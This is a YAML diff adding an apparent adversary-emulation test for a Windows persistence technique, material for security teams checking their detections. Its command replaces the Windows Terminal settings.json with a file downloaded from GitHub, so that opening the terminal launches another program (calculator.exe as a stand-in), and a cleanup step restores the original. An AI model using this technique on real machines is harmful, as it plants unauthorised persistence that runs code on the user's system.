@@ -1,0 +1,38 @@
+technique_id: T1547.015
+name: 'Boot or Logon Autostart Execution: Login Items'
+platform: windows
+tests:
+- name: Persistence by modifying Windows Terminal profile
+  description: Modify Windows Terminal settings.json file to gain persistence. [Twitter
+    Post](https://twitter.com/nas_bench/status/1550836225652686848)
+  command: 'mv #{settings_json_def} #{settings_json_tmp}
+
+    Invoke-WebRequest "https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1547.015/src/settings.json?raw=true"
+    -OutFile "#{settings_json_def}"
+
+    wt.exe
+
+    '
+  cleanup: 'mv -Force #{settings_json_tmp} #{settings_json_def}
+
+    taskkill /F /IM "#{calculator}" > $null
+
+    '
+  input_arguments:
+    calculator:
+      description: Test program used to imitate a maliciously called program.
+      type: string
+      default: calculator.exe
+    settings_json_def:
+      description: Default file for Windows Terminal to replace the default profile
+        with a backdoor to call another program.
+      type: path
+      default: ~\AppData\Local\Packages\Microsoft.WindowsTerminal_8wekyb3d8bbwe\LocalState\settings.json
+    settings_json_tmp:
+      description: Temp file for Windows Terminal.
+      type: path
+      default: ~\AppData\Local\Temp\settings.json
+    wt_exe:
+      description: Windows Terminal executable.
+      type: path
+      default: ~\AppData\Local\Microsoft\WindowsApps\Microsoft.WindowsTerminal_8wekyb3d8bbwe\wt.exe
